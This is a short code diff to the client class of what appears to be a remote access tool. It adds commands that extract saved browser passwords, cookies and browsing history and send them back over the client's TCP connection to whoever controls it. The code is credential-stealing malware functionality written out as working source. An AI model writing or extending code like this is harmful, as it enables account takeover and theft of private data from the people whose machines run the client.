@@ -216,8 +216,23 @@ class Client(TCPBase):
 
         elif command == CommandID.GET_PASSWORDS:
             password_extractor = BrowserPasswordExtractor()
-            output = password_extractor.extract_all()
-            self._log(f"Extracted {len(output)} password entries", severity="info")
+            output = password_extractor.extract_passwords()
+            self._log("Extracted password entries", severity="info")
+            self.send(json.dumps(output))
+
+        elif command == CommandID.GET_HISTORY:
+            extractor = BrowserPasswordExtractor()
+            output = extractor.extract_history()
+            self.send(json.dumps(output))
+
+        elif command == CommandID.GET_COOKIES:
+            extractor = BrowserPasswordExtractor()
+            output = extractor.extract_cookies()
+            self.send(json.dumps(output))
+
+        elif command == CommandID.GET_BROWSER_ALL:
+            extractor = BrowserPasswordExtractor()
+            output = extractor.extract_all()
             self.send(json.dumps(output))
 
     def _handle_universal_commands(self, command: str) -> None:
